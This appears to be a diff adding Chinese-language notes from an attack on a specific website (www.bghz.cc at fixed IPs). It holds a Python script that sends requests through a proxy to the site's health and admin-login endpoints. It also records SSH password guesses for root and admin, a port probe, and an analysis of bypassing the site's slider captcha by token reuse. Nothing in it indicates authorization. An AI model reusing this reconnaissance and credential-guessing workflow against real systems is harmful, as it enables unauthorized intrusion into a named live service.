@@ -1,0 +1,26 @@
+通道复验脚本核心（requests 经代理直连 IP，Host 头路由）：
+```python
+import requests, json
+px = "http://103.237.102.191:11111"
+H = {"Host":"www.bghz.cc","User-Agent":"Mozilla/5.0",
+     "Origin":"https://www.bghz.cc","Referer":"https://www.bghz.cc/login",
+     "Content-Type":"application/json","Accept":"application/json"}
+r = requests.get("https://23.136.252.254/api/health", headers=H,
+                 proxies={"http":px,"https":px}, verify=False, timeout=15)
+print(r.status_code, r.text)
+# → 200 {"code":200,"msg":"ok","data":{"db":"up","redis":"up","uptime":N}}
+
+r = requests.post("https://23.136.252.254/api/auth/login", headers=H,
+                  data=json.dumps({"userName":"admin","password":"x"}),
+                  proxies={"http":px,"https":px}, verify=False, timeout=15)
+print(r.status_code, r.text)
+
+# SSH 面（paramiko，socket 来自 HTTP CONNECT）
+# auth_none -> BadAuthenticationType.allowed_types = ['publickey','password']
+```
+
+利用上限（逐项实测）：
+- 9005/tcp：任意 Host + 任意出口 → HTTP/1.1 444 Content-Length:0（nginx default deny，无管理面）。
+- 22/tcp：OpenSSH_10.0p2 Debian-7+deb13u4，密码认证开启；root/bghz2026、admin/bghz2026、root/Bghz@2026 全部 denied。
+- /api/captcha/slider/verify：恒 {"code":4013,"msg":"页面已更新，请刷新后重试"}；前端把 4013 当 staleBundle 强制 reload，滑块 token 复用解锁 428 的路线在当前版本不可用。
+- 滑块 verify 请求体按前端源码为 {captchaId,x}（x 为图像坐标 0..width-pieceWidth），不传 y；x 计算：拖拽比例 × (imageWidth - pieceWidth)。
